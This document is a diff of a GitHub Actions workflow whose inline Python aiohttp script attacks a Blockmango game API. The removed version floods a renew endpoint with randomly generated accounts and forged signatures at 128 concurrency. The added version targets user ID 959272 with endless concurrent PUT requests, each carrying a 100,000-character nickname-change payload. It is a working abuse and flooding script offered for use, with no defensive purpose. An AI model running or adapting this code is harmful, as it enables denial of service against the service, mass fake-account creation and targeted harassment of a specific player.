@@ -1,4 +1,4 @@
-name: Renew Account Generator (aiohttp)
+name: Nickname Update 959272 (aiohttp)
 
 on:
   workflow_dispatch:
@@ -16,7 +16,9 @@ jobs:
       - name: Install dependencies
         run: python -m pip install --upgrade aiohttp
 
-      - name: Run account renew generator
+      - name: Run nickname update for 959272
+        env:
+          ACCESS_TOKEN: ${{ secrets.BMG_ACCESS_TOKEN }}
         run: |
           python - <<'EOF'
           import asyncio
@@ -24,105 +26,132 @@ jobs:
           import itertools
           import json
           import os
+          import re
           import aiohttp
 
           BASE = "https://blockmango-api-2020-9jsjss.onrender.com"
-          RENEW_PATH = "/user/api/v1/app/renew"
-          URL = BASE + RENEW_PATH
+          UPDATE_PATH = "/user/api/v1/user/info"
 
-          PACKAGE_NAME = "private"
-          ANDROID_VERSION = "32"
-          OS_NAME = "android"
-          APP_VERSION = "4003"
-          USER_ID = "876696"
+          ACCESS_TOKEN = os.environ.get("ACCESS_TOKEN", "")
+          NICK_CMD = "/change nickname "
 
-          MAX_ACCOUNT_LEN = 10
-          CONCURRENCY = 128
-          REQUEST_TIMEOUT_SEC = 10
-          LOG_EVERY = 25
+          DETAILS_LEN = 100_000
+          MAX_HEADER_UID_LEN = 256
+          TARGET_ID = "959272"
 
-          FIXED_SIGN = None
-          SIGN_SECRET = ""
+          CONCURRENCY = 32
+          REQUEST_TIMEOUT_SEC = 20
 
+          _SURROGATE_RE = re.compile(r"[\ud800-\udfff]")
           attempt_counter = itertools.count(1)
-          ok_counter = itertools.count(0)
-          err_counter = itertools.count(0)
-
-          BASE_HEADERS = {
-              "userid": USER_ID,
-              "access-token": "",
-              "packagename": PACKAGE_NAME,
-              "androidversion": ANDROID_VERSION,
-              "os": OS_NAME,
-              "appversion": APP_VERSION,
-              "accept-encoding": "gzip, deflate",
-              "user-agent": "okhttp/3.12.1",
-          }
 
 
-          def make_hash_name(max_len: int = MAX_ACCOUNT_LEN) -> str:
-              return hashlib.blake2b(os.urandom(16), digest_size=8).hexdigest()[:max_len]
+          def clean_str(val: str) -> str:
+              return _SURROGATE_RE.sub("", val)
 
 
-          def make_sign(account: str, device_id: str) -> str:
-              if FIXED_SIGN is not None:
-                  return FIXED_SIGN
-              return hashlib.sha1(f"{account}{device_id}{SIGN_SECRET}".encode("utf-8")).hexdigest()
+          def format_header_uid(base_uid: str) -> str:
+              cleaned = clean_str(base_uid).strip()
+              return cleaned[:MAX_HEADER_UID_LEN] if len(cleaned) > MAX_HEADER_UID_LEN else cleaned
 
 
-          async def worker(session: aiohttp.ClientSession, timeout: aiohttp.ClientTimeout) -> None:
+          def gen_random_hash(length: int) -> str:
+              chunks: list[str] = []
+              cur = 0
+              idx = 0
+              while cur < length:
+                  seed = f"{idx}:{os.urandom(16).hex()}".encode("utf-8")
+                  digest = (
+                      hashlib.sha256(seed).hexdigest()
+                      + hashlib.sha512(seed).hexdigest()
+                      + hashlib.blake2b(seed, digest_size=32).hexdigest()
+                  )
+                  chunks.append(digest)
+                  cur += len(digest)
+                  idx += 1
+              out = clean_str("".join(chunks)[:length])
+              if len(out) < length:
+                  out = (out + ("0" * length))[:length]
+              return out[:length]
+
+
+          def gen_details(length: int = DETAILS_LEN) -> str:
+              prefix = NICK_CMD
+              budget = max(0, length - len(prefix))
+              nick_hash = gen_random_hash(budget)
+              return clean_str(prefix + nick_hash)[:length]
+
+
+          def build_payload() -> tuple[bytes, int]:
+              details_val = gen_details(DETAILS_LEN)
+              payload = {"details": details_val}
+              raw_bytes = json.dumps(
+                  payload,
+                  separators=(",", ":"),
+                  ensure_ascii=True,
+              ).encode("utf-8", errors="replace")
+              return raw_bytes, len(details_val)
+
+
+          def make_headers(uid: str, token: str) -> dict[str, str]:
+              return {
+                  "userid": uid,
+                  "userId": uid,
+                  "access-token": token,
+                  "packagename": "private",
+                  "androidversion": "32",
+                  "os": "android",
+                  "appversion": "4003",
+                  "language": "en_US",
+                  "accept-encoding": "gzip",
+                  "user-agent": "okhttp/3.12.1",
+                  "content-type": "application/json; charset=UTF-8",
+              }
+
+
+          async def worker(session: aiohttp.ClientSession, uid: str, timeout: aiohttp.ClientTimeout) -> None:
+              headers = make_headers(uid, ACCESS_TOKEN)
               while True:
                   n = next(attempt_counter)
-                  account = make_hash_name(MAX_ACCOUNT_LEN)
-                  device_id = os.urandom(8).hex()
-                  sign = make_sign(account, device_id)
-
-                  headers = {
-                      **BASE_HEADERS,
-                      "bmg-device-id": device_id,
-                      "bmg-sign": sign,
-                  }
+                  raw_bytes, details_len = build_payload()
 
                   try:
-                      async with session.post(
-                          URL,
-                          params={"account": account},
+                      async with session.put(
+                          BASE + UPDATE_PATH,
                           headers=headers,
+                          data=raw_bytes,
                           timeout=timeout,
                       ) as resp:
-                          next(ok_counter)
-                          text = await resp.text()
-                          if n % LOG_EVERY == 0 or resp.status != 200:
-                              try:
-                                  body_str = json.dumps(
-                                      json.loads(text),
-                                      separators=(",", ":"),
-                                      ensure_ascii=False,
-                                  )
-                              except Exception:
-                                  body_str = text.strip().replace("\r", " ").replace("\n", " ")[:200]
-                              print(f"[#{n}] acct={account} st={resp.status} body={body_str}", flush=True)
+                          full_body = clean_str(await resp.text())
+                          preview = (
+                              full_body
+                              if len(full_body) <= 300
+                              else f"{full_body[:300]}... ({len(full_body)} chars)"
+                          )
+                          print(
+                              f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} "
+                              f"status={resp.status} resp_len={len(full_body)} body={preview}",
+                              flush=True,
+                          )
                   except Exception as exc:
-                      next(err_counter)
-                      if n % LOG_EVERY == 0:
-                          print(f"[#{n}] acct={account} ERR={type(exc).__name__}:{str(exc)[:120]}", flush=True)
+                      err_type = type(exc).__name__
+                      err_msg = clean_str(str(exc)).strip().replace("\r", " ").replace("\n", " ")
+                      detail = f"{err_type}: {err_msg}" if err_msg else err_type
+                      print(
+                          f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} ERR={detail}",
+                          flush=True,
+                      )
 
 
           async def main() -> None:
-              connector = aiohttp.TCPConnector(
-                  limit=CONCURRENCY,
-                  limit_per_host=CONCURRENCY,
-                  ttl_dns_cache=600,
-                  enable_cleanup_closed=True,
-              )
-              timeout = aiohttp.ClientTimeout(
-                  total=REQUEST_TIMEOUT_SEC,
-                  connect=5,
-                  sock_read=REQUEST_TIMEOUT_SEC,
-              )
+              uid = format_header_uid(TARGET_ID)
+              print(f"uid={uid} concurrency={CONCURRENCY} details_len={DETAILS_LEN}", flush=True)
+
+              timeout = aiohttp.ClientTimeout(total=REQUEST_TIMEOUT_SEC)
+              connector = aiohttp.TCPConnector(limit=CONCURRENCY, ttl_dns_cache=300)
               async with aiohttp.ClientSession(connector=connector) as session:
                   tasks = [
-                      asyncio.create_task(worker(session, timeout))
+                      asyncio.create_task(worker(session, uid, timeout))
                       for _ in range(CONCURRENCY)
                   ]
                   await asyncio.gather(*tasks)
